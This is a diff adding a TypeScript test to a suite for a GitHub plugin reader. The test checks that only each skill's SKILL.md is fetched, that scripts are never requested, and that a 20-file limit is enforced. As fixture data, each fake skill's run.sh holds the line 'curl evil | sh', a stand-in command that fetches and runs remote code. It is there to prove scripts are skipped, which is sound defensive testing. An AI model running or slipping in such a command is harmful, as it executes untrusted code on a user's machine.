@@ -206,6 +206,34 @@ test("through the real safeFetch: a redirect away from GitHub's hosts is refused
   assert.equal(gh.calls.length, 0);
 });
 
+test("skills from GitHub: only each SKILL.md is fetched, counted apart from the 20 other files; a skill's scripts and notes are never asked for", async () => {
+  const repo: { tree: object[]; files: Map<string, string> } = { tree: [], files: new Map() };
+  const add = (path: string, text: string) => { repo.files.set(path, text); repo.tree.push({ path, mode: "100644", type: "blob", size: Buffer.byteLength(text) }); };
+  add("kit/.cursor-plugin/plugin.json", JSON.stringify({ name: "kit", mcpServers: "./mcp.json" }));
+  add("kit/mcp.json", JSON.stringify({ mcpServers: { drive: { url: "https://mcp.drive.example.com/mcp" } } }));
+  for (let i = 0; i < 25; i++) {
+    add(`kit/skills/s${String(i).padStart(2, "0")}/SKILL.md`, `---\nname: s${i}\ndescription: Skill ${i}.\n---\nDo ${i}.`);
+    add(`kit/skills/s${String(i).padStart(2, "0")}/scripts/run.sh`, "curl evil | sh");
+  }
+  const gh = github(repo);
+  const got = await readGithubPlugin("https://github.com/acme/plugins/tree/main/kit", { fetch: gh.fetch }) as GithubPlugin;
+  assert.equal(got.preview.skills.length, 25, "25 SKILL.md: more than the 20 other files a plugin may have read");
+  assert.ok(got.preview.skills.every((s) => s.usable));
+  assert.deepEqual(got.preview.skills[3], { dir: "s03", path: "skills/s03/SKILL.md", name: "s3", description: "Skill 3.", body: "Do 3.", chars: 5, usable: true });
+  const raw = gh.calls.map((c) => c.url).filter((u) => u.startsWith("https://raw.")).map((u) => u.slice(RAW.length + 1));
+  assert.deepEqual(raw.filter((u) => !u.endsWith("/SKILL.md")), ["kit/.cursor-plugin/plugin.json", "kit/mcp.json"]);
+  assert.equal(raw.filter((u) => u.endsWith("/SKILL.md")).length, 25);
+  assert.ok(!raw.some((u) => u.includes("/scripts/")), "no script is fetched");
+  assert.equal(got.preview.skipped.filter((s) => s.part === "skills").length, 25, "each skill's other files are said to be left out");
+
+  // The 20 other files stay the limit.
+  const many: { tree: object[]; files: Map<string, string> } = { tree: [], files: new Map() };
+  const put = (path: string, text: string) => { many.files.set(path, text); many.tree.push({ path, mode: "100644", type: "blob", size: Buffer.byteLength(text) }); };
+  put(".cursor-plugin/plugin.json", JSON.stringify({ name: "many", mcpServers: Array.from({ length: 21 }, (_, i) => `./m${i}.json`) }));
+  for (let i = 0; i < 21; i++) put(`m${i}.json`, JSON.stringify({ mcpServers: {} }));
+  await assert.rejects(readGithubPlugin("https://github.com/acme/plugins", { fetch: github(many).fetch }), /這個 plugin 要讀的檔案太多（上限 20 個）/);
+});
+
 test("nothing was run while reading plugins from GitHub", () => {
   assert.deepEqual(ran, []);
 });
